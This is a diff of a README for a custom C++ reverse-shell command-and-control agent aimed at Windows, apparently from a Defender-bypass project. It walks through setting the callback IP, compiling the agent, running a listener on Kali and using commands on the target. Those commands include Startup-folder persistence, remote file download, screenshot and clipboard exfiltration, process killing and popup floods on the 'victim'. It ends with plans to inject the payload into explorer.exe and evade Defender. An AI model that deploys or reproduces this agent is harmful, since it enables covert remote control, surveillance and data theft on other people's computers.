@@ -1,99 +1,119 @@
 # C2 Agent Instructions (Standalone Stage)
 
-This guide covers how to compile, deploy, and interact with the custom C++ C2 Agent directly. 
-
-*(Note: This does not cover the Defender evasion loader pipeline yet. This is for testing the raw payload & agent).*
-
-## 📋 Dependencies 
-
-- **Attacker Machine:** Kali Linux (for the listener)
-- **Target Machine:** Windows 10/11 (to run the agent)
-- **Compiler:** MinGW (for compiling the C++ payload)
-- **Network:** Both machines must be able to ping each other (e.g., Host-Only or Bridged adapter in a VM).
+This guide covers configuring, compiling, and operating the custom C++ C2 Agent in standalone mode, plus exfiltrating files back to Kali.
 
 ---
 
 ## 📥 Step 0: Clone the Repository
 
-First, clone this repository to your local machine:
-
 ```bash
 git clone https://github.com/narkisiuria/Custom-Rshell-C2-Defender11-Bypass-Agent-Framework.git
-```
-```bash
 cd Custom-Rshell-C2-Defender11-Bypass-Agent-Framework
 ```
 
 ## 🛠️ Step 1: Configure the Agent
-
-Before compiling, you must tell the agent where to connect back to.
-1. Open `agent/client.cpp`.
-2. Scroll down to the `main()` function.
-3. Find the `inet_addr()` function and change the IP address to your **Kali machine's IP**:
-   
-```cpp
-serverAddr.sin_addr.s_addr = inet_addr("192.168.7.35"); // <-- CHANGE THIS
-```
-(Optional) Change the port if you aren't using 5555:
+Open agent/code/client.cpp and update the callback IP and port inside main() to match your Kali machine:
 
 ```cpp
-serverAddr.sin_port = htons(5555); // <-- CHANGE THIS (OPTIONAL)
+serverAddr.sin_port = htons(5555);
+serverAddr.sin_addr.s_addr = inet_addr("192.168.x.x"); // <-- Your Kali IP
 ```
 
-## ⚙️ Step 2: Compile the Agent
-You must compile this on a Windows machine (or cross-compile on Kali).
-
-If compiling on Windows (MinGW):
-Open PowerShell in the agent directory and run:
+## ⚙️ Step 2: Compile the Agent (Windows)
+From the folder containing client.cpp, compile with MinGW:
 
 ```powershell
-g++ client.cpp -o client.exe -lws2_32 -static
+g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -static
 ```
 
-+ -lws2_32: Links the Windows socket library.
+Required libraries:
 
-+ -static: Statically links the C++ runtime so the .exe is portable.
+-lws2_32: Winsock networking
 
-## 🎧 Step 3: Start the Listener
-On your Kali Linux machine, open a terminal and start a raw TCP listener.
+-lurlmon: URLDownloadToFileA (download command)
 
-We use rlwrap to give you arrow-key history and backspace support in your shell.
+-lgdi32: Screen capture / GDI (screenshot command)
+
+-luser32: Clipboard & MessageBox APIs (getclipboard, popup)
+
+-static: Standalone executable with no external MinGW DLL dependencies
+
+## 🎧 Step 3: Start the Custom Listener (Kali)
+Do not use raw nc if you plan to use screenshot (binary BMP transfer will corrupt the terminal). Use the included listener.py:
 
 ```bash
-rlwrap nc -lvnp 5555
+python3 listener.py
 ```
 
-## 🚀 Step 4: Execute the Agent
-Transfer client.exe to your Windows target.
+Expected output:
 
-Double-click it, or run it via PowerShell:
+```text
+[*] Listening on 0.0.0.0:5555...
+```
+
+## 🚀 Step 4: Execute the Agent (Windows)
+Run client.exe on the Windows target:
 
 ```powershell
 .\client.exe
 ```
 
-THIS SHOULD NOT HAPPEN BUT If Windows Defender or the Firewall prompts you, click Allow Access.
+If Windows Firewall prompts, allow private network access. Once connected, Kali prints the colored C2 banner and the initial prompt.
 
-Look at your Kali terminal. You should see the color-coded C2 banner and a command prompt.
+## 💻 Step 5: Command Reference
+Standard Windows commands (whoami, dir, type, tasklist, etc.) work as a normal reverse shell.
 
-## 💻 Step 5: Using the C2 Agent
-Once connected, you have a fully interactive shell. You can run standard Windows commands like whoami, dir, ipconfig, or cd.
+Custom Commands
 
-Custom Commands:
-sysinfo
-Gathers Hostname, Username, Domain, exact OS Build (Windows 10 vs 11), and whether the agent is running as Admin.
+Command	Description	Example
 
-persist
-Copies client.exe into the Windows Startup folder (%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup). The agent will automatically connect back every time the victim reboots.
++ sysinfo	Hostname, username, domain, Windows build (Win10/11), admin status	sysinfo
 
-popup <message>
-Spawns a standard Windows MessageBox on the victim's screen with your custom text.
-(Example: popup You have been hacked)
++ persist	Copies client.exe to %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup	persist
 
-popflood <message> <count>
-Spawns count number of popups at random locations on the screen.
-(Warning: Do not set count above 50, or you will exhaust the victim's thread limit and crash the agent).
-(Example: popflood hello 20)
++ popup <msg>	Spawns a MessageBox on the target	popup hello from C2
 
-exit
-Gracefully closes the socket and terminates the agent on the target.
++ popflood <msg> <count>	Spawns count popups at random screen coordinates (cap count around 20–50 to avoid thread exhaustion)	popflood test 15
+
++ download <url> <dest>	Downloads a file from a URL to target disk	download https://example.com/robots.txt test.txt
+
++ screenshot [path]	Captures the screen, writes a BMP (default screen.bmp), and streams it back to listener.py on Kali	screenshot or screenshot C:\temp\out.bmp
+
++ getclipboard	Reads the current Windows clipboard text and sends it to Kali	getclipboard
+
++ kill <pid>	Terminates the process with the given PID (checks ERROR_ACCESS_DENIED / invalid PID)	kill 28708
+
++ show cmd	Prints the command panel again	show cmd
+
++ exit	Closes the socket and exits the agent	exit
+
+## 📸 Viewing Exfiltrated Screenshots (Kali)
+
+When you run screenshot, listener.py saves the transferred BMP in your current directory:
+
+```bash
+ls -lh screen.bmp
+xdg-open screen.bmp
+```
+
+## 🧪 Testing Examples
+Clipboard:
+
+On Windows: echo "clipboard test" | clip
+
+On Kali C2: getclipboard
+
+Kill a process:
+
+On Windows: tasklist | findstr notepad
+
+On Kali C2: kill <PID>
+
+Screenshot exfil:
+
+On Kali C2: screenshot
+
+Wait for [+] Saved file: screen.bmp
+
+## ⚠️ Stage 2 Note (Loader / Donut)
+The standalone .exe runs cleanly when tested directly against Defender. When weaponized through Donut + the C Loader (VirtualAllocEx + CreateRemoteThread into explorer.exe), Defender's behavioral engine flags the injection/PE-mapping behavior. Evasion upgrades (APC injection / direct syscalls / removing Donut bypass flags) are part of the next stage.
